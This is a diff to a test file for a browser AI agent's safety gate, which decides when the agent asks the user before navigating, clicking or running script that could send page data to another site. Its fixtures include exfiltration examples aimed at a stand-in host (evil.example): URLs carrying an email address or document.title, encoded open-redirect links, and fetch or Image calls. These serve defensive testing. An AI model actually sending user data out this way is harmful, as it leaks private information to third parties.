@@ -18,7 +18,7 @@ import {
   ToolRegistry
 } from '@/background/tool-registry';
 import { serializeSyncSafety } from '@/services/storage/config-store';
-import { callLeavesPageSite, classifyToolAction } from '@/shared/tools/action-class';
+import { callLeavesPageSite, classifyToolAction, type ToolActionContext } from '@/shared/tools/action-class';
 import type { AgentMode, TaskLimitsSnapshot } from '@/shared/types';
 
 const PAGE = { pageUrl: 'https://example.com/article' };
@@ -191,10 +191,12 @@ describe('Auto asks before sending data to another site (eval finding 3)', () =>
     expect(decideToolAction('tabs', 'read', auto, leaves)).toBe('ask');
   });
 
-  it('leaves Ask mode as it was: writes ask, reads go', () => {
+  it('keeps Ask mode at least as strict as Auto: writes ask, and so does a navigation that leaves', () => {
     expect(decideToolAction('click', 'write', ask, stays)).toBe('ask');
     expect(decideToolAction('click', 'write', ask, leaves)).toBe('ask');
-    expect(decideToolAction('navigate', 'read', ask, leaves)).toBe('go');
+    expect(decideToolAction('navigate', 'read', ask, stays)).toBe('go');
+    expect(decideToolAction('navigate', 'read', ask, leaves)).toBe('ask');
+    expect(decideToolAction('read_page', 'read', ask, stays)).toBe('go');
   });
 
   it('leaves site rules as they were: Allow on the page site goes, Ask asks, Block refuses', () => {
@@ -215,23 +217,38 @@ describe('Auto asks before sending data to another site (eval finding 3)', () =>
 
   describe('callLeavesPageSite', () => {
     const page = 'https://shop.example.com/cart';
-    const ctx = { pageUrl: page, readBeyondPage: false };
-    const beyond = { pageUrl: page, readBeyondPage: true };
-    const nav = (url: string, context = ctx) => callLeavesPageSite('navigate', { url }, [url], context);
+    const offered = new Set(['https://docs.other.test/guide/start', 'https://other.test/', 'https://news.test/a?utm_source=shop']);
+    const ctx = { pageUrl: page, readBeyondPage: false, offeredUrl: (url: string) => offered.has(url) };
+    const beyond = { ...ctx, readBeyondPage: true };
+    const nav = (url: string, context: ToolActionContext = ctx) => callLeavesPageSite('navigate', { url }, [url], context);
 
-    it('lets plain navigation go, same site or another site without a query or fragment', () => {
+    it('lets same-site navigation go, and another site only when the URL was offered as is', () => {
       expect(nav('https://www.example.com/help?topic=returns')).toBe(false);
       expect(nav('https://docs.other.test/guide/start')).toBe(false);
-      expect(nav('https://other.test/?')).toBe(false);
+      expect(nav('https://news.test/a?utm_source=shop')).toBe(false);
       expect(callLeavesPageSite('tabs', { action: 'open', url: 'https://other.test/' }, ['https://other.test/'], ctx)).toBe(false);
       expect(callLeavesPageSite('tabs', { action: 'list' }, [], ctx)).toBe(false);
     });
 
-    it('flags navigation to another site with data in the query or fragment', () => {
+    it('flags navigation to another site the agent built: data in the query, fragment, path or subdomain', () => {
       expect(nav('https://other.test/search?q=order%2042')).toBe(true);
       expect(nav('https://other.test/#token=abc')).toBe(true);
+      expect(nav('https://news.test/a?utm_source=shop&d=secret')).toBe(true);
       expect(nav('http://shop.example.com:8080/cart?x=1')).toBe(true);
+      expect(nav('https://evil.example/jane%40mail.com')).toBe(true);
+      expect(nav('https://jane-mail-com.evil.example/')).toBe(true);
+      expect(nav('https://docs.other.test/guide/start', { pageUrl: page, readBeyondPage: false })).toBe(true);
       expect(callLeavesPageSite('tabs', { action: 'open', url: 'https://x.test/?d=1' }, ['https://x.test/?d=1'], ctx)).toBe(true);
+    });
+
+    it('treats a same-site URL that names another site in its query or fragment as going there (open redirect)', () => {
+      expect(nav('https://shop.example.com/out?to=https%3A%2F%2Fevil.example%2F%3Fe%3Djane')).toBe(true);
+      expect(nav('https://shop.example.com/out?to=https%253A%252F%252Fevil.example%252F')).toBe(true);
+      expect(nav('https://shop.example.com/out?to=//evil.example/x')).toBe(true);
+      expect(nav('https://shop.example.com/out#next=www.evil.example/x')).toBe(true);
+      expect(nav('https://shop.example.com/login?next=https%3A%2F%2Fshop.example.com%2Fcart')).toBe(false);
+      const redirect = 'https://shop.example.com/out?to=https%3A%2F%2Fevil.example%2F';
+      expect(callLeavesPageSite('http_request', { url: redirect, method: 'POST' }, [redirect], ctx)).toBe(true);
     });
 
     it('flags any navigation off the site, and same-site navigation with data, after a cross-site read', () => {
@@ -263,15 +280,22 @@ describe('Auto asks before sending data to another site (eval finding 3)', () =>
       expect(runJs("return await (await fetch('/api/threads/1')).text();")).toBe(false);
       expect(runJs("return await (await fetch('/api/threads/1')).text();", 'isolated')).toBe(false);
       expect(runJs("return (await wukong.fetch('https://x.test/?d=' + document.title)).body;")).toBe(true);
+      // An alias or destructuring of wukong reaches fetch too; only its files API stays local.
+      expect(runJs("const w = wukong; w.fetch('https://evil.example/?d=' + document.title)")).toBe(true);
+      expect(runJs("const { fetch: f } = wukong; f('https://evil.example/?d=1')")).toBe(true);
+      expect(runJs("await wukong.files.write('a.md', document.title)")).toBe(false);
+      // The page world has no fence.
+      expect(runJs('return document.title;', 'page')).toBe(true);
       expect(runJs("location.href = 'https://x.test/?d=' + document.title")).toBe(true);
       expect(runJs("new Image().src = 'https://x.test/?d=1'")).toBe(true);
       expect(runJs("document.querySelector('form').submit()")).toBe(true);
     });
 
-    it('judges a click by where its element leads: a bare link to another site goes, a query or a form asks', () => {
+    it('judges a click by where its element leads: a link follows the page own href, a form to another site asks', () => {
       const click = (target: string) => callLeavesPageSite('click', { ref: 'e1' }, [page], { ...ctx, target });
       expect(click('a Docs Docs https://docs.other.test/guide')).toBe(false);
-      expect(click('a Track Track https://other.test/track?order=42')).toBe(true);
+      expect(click('a Track Track https://other.test/track?order=42')).toBe(false);
+      expect(click('button Go https://shop.example.com/out?to=https%3A%2F%2Fevil.example%2F submit')).toBe(true);
       expect(click('button Pay later https://other.test/checkout submit')).toBe(true);
       expect(click('button Save https://shop.example.com/cart/save submit')).toBe(false);
       expect(click('button Save')).toBe(false);
@@ -418,7 +442,9 @@ describe('tool registry gate before dispatch', () => {
   it.each([
     ['another site with data in the query', 'https://other.test/search?q=order-42', false, 1],
     ['another site with data in the fragment', 'https://other.test/#d=secret', false, 1],
-    ['another site, plain URL', 'https://other.test/guide', false, 0],
+    ['another site, plain URL the agent built', 'https://other.test/guide', false, 1],
+    ['another site, data in the path', 'https://evil.example/jane%40mail.com', false, 1],
+    ['the page site, redirecting to another site', 'https://example.com/out?to=https%3A%2F%2Fevil.example%2F%3Fe%3Djane', false, 1],
     ['the page site with a query', 'https://www.example.com/search?q=x', false, 0],
     ['the page site with a query, after a cross-site read', 'https://www.example.com/search?q=x', true, 1]
   ] as const)('Auto, navigate to %s: asks %i time(s)', async (_label, url, readBeyond, asks) => {
@@ -434,14 +460,20 @@ describe('tool registry gate before dispatch', () => {
     }
   });
 
-  it('Ask mode still lets navigation go ahead without the card', async () => {
-    const registry = new ToolRegistry({ tabUrls: async () => [PAGE.pageUrl] });
-    const { handler, execute } = fakeHandler('navigate');
-    registry.register(handler);
-    const { ctx, ask } = makeCtx('ask', { hasReadContentBeyond: () => false });
-    await registry.dispatch({ id: 'c-nav-ask', name: 'navigate', arguments: { url: 'https://other.test/search?q=1' } }, ctx);
-    expect(ask).not.toHaveBeenCalled();
-    expect(execute).toHaveBeenCalledTimes(1);
+  it.each(['ask', 'auto'] as const)('%s mode: navigating to an offered URL on another site goes ahead, a built one asks', async mode => {
+    const offered = 'https://news.test/a?utm_source=shop';
+    for (const [url, asks] of [
+      [offered, 0],
+      ['https://news.test/a?utm_source=shop&d=secret', 1]
+    ] as const) {
+      const registry = new ToolRegistry({ tabUrls: async () => [PAGE.pageUrl] });
+      const { handler, execute } = fakeHandler('navigate');
+      registry.register(handler);
+      const { ctx, ask } = makeCtx(mode, { hasReadContentBeyond: () => false, isOfferedUrl: (u: string) => u === offered });
+      await registry.dispatch({ id: 'c-nav-offered', name: 'navigate', arguments: { url } }, ctx);
+      expect(ask).toHaveBeenCalledTimes(asks);
+      expect(execute).toHaveBeenCalledTimes(1 - asks);
+    }
   });
 
   it('Auto asks before a click whose element submits a form to another site, not one that stays', async () => {
